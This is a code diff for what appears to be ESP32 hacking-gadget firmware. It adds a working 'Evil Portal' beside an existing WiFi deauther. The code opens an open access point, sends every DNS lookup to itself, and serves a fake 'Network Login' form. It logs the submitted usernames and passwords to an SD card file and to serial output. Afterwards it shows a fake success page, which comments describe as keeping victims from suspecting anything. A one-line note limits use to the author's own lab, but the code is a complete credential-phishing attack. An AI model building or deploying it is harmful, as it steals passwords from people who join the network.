@@ -202,3 +202,106 @@ void Deauther() {
   showMessage("Deauther", "Stopped");
   delay(600);
 }
+
+// ==================== EVIL PORTAL (captive portal) ====================
+//
+// Sobe um softAP aberto, força DNS wildcard para o IP do AP (todo dominio
+// aponta para nos) e serve um formulario de login fake. As credenciais
+// capturadas sao gravadas em /portalog.txt no SD (se houver).
+// Uso autorizado apenas — rede propria / laboratorio.
+
+#include <WebServer.h>
+#include <DNSServer.h>
+
+#define PORTAL_SSID   "ScaryRF-Portal"
+#define PORTAL_LOG    "/portalog.txt"
+
+static WebServer portalServer(80);
+static DNSServer portalDns;
+static const byte DNS_PORT = 53;
+static int portalCaptures = 0;
+static IPAddress portalIp(192, 168, 4, 1);
+
+static const char PORTAL_HTML[] = R"rawliteral(<!DOCTYPE html><html><head><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Sign in</title><style>body{font-family:sans-serif;background:#111;color:#eee;text-align:center}
+.card{max-width:320px;margin:40px auto;background:#222;padding:24px;border-radius:12px}
+input{width:92%;padding:10px;margin:6px 0;border-radius:6px;border:none}
+button{width:100%;padding:12px;margin-top:10px;border:none;border-radius:6px;background:#0a84ff;color:#fff;font-size:16px}</style></head>
+<body><div class="card"><h2>Network Login</h2><p>This network requires authentication.</p>
+<form method="POST" action="/login">
+<input name="user" placeholder="Username or email" autocomplete="off">
+<input name="pass" type="password" placeholder="Password">
+<button type="submit">Connect</button></form></div></body></html>)rawliteral";
+
+// Pagina exibida apos o envio: finge sucesso para a vitima nao desconfiar.
+static const char PORTAL_THANKS[] = R"rawliteral(<!DOCTYPE html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"></head>
+<body style="font-family:sans-serif;background:#111;color:#eee;text-align:center;padding-top:60px">
+<h2>Connected</h2><p>You are now signed in to the network.</p></body></html>)rawliteral";
+
+static void portalHandleRoot() {
+  portalServer.send(200, "text/html", PORTAL_HTML);
+}
+
+static void portalHandleLogin() {
+  String user = portalServer.hasArg("user") ? portalServer.arg("user") : "";
+  String pass = portalServer.hasArg("pass") ? portalServer.arg("pass") : "";
+  portalCaptures++;
+
+  if (sdAvailable) {
+    File f = SD.open(PORTAL_LOG, FILE_WRITE);
+    if (f) {
+      f.printf("[%lu] user=%s pass=%s\n", millis(), user.c_str(), pass.c_str());
+      f.close();
+    }
+  }
+  Serial.printf("[portal] capture: %s / %s\n", user.c_str(), pass.c_str());
+  portalServer.send(200, "text/html", PORTAL_THANKS);
+}
+
+void EvilPortal() {
+  // Mesma protecao do Deauther: sem a ISR do RCSwitch ativa durante o WiFi.
+  mySwitch.disableReceive();
+  detachInterrupt(digitalPinToInterrupt(RX_PIN));
+
+  static const CmdEntry cmds[] = { { CMD_LEFT, "Stop" } };
+
+  WiFi.mode(WIFI_AP);
+  WiFi.softAPConfig(portalIp, portalIp, IPAddress(255, 255, 255, 0));
+  WiFi.softAP(PORTAL_SSID); // aberto: as pessoas conectam "para tentar internet"
+
+  portalDns.start(DNS_PORT, "*", portalIp);
+  portalServer.on("/", HTTP_GET, portalHandleRoot);
+  portalServer.on("/login", HTTP_POST, portalHandleLogin);
+  portalServer.onNotFound(portalHandleRoot); // qualquer dominio -> pagina de login
+  portalServer.begin();
+
+  unsigned long clients = 0;
+  while (!btnLeft.isPressed()) {
+    portalDns.processNextRequest();
+    portalServer.handleClient();
+
+    static unsigned long lastDraw = 0;
+    if (millis() - lastDraw > 300) {
+      lastDraw = millis();
+      clients = WiFi.softAPgetStationNum();
+      u8g2.clearBuffer();
+      u8g2.setFont(u8g2_font_6x10_tf);
+      u8g2.drawStr(0, 12, "Evil Portal");
+      u8g2.setCursor(0, 26);
+      u8g2.printf("SSID: %s", PORTAL_SSID);
+      u8g2.setCursor(0, 40);
+      u8g2.printf("Clients:%d Capt:%d", (int)clients, portalCaptures);
+      drawCommandBar(cmds, 1);
+      u8g2.sendBuffer();
+    }
+    delay(5);
+  }
+
+  portalServer.close();
+  portalDns.stop();
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+  mySwitch.enableReceive(RX_PIN);
+  showMessage("Portal closed", sdAvailable ? "Log: " PORTAL_LOG : NULL);
+  delay(900);
+}
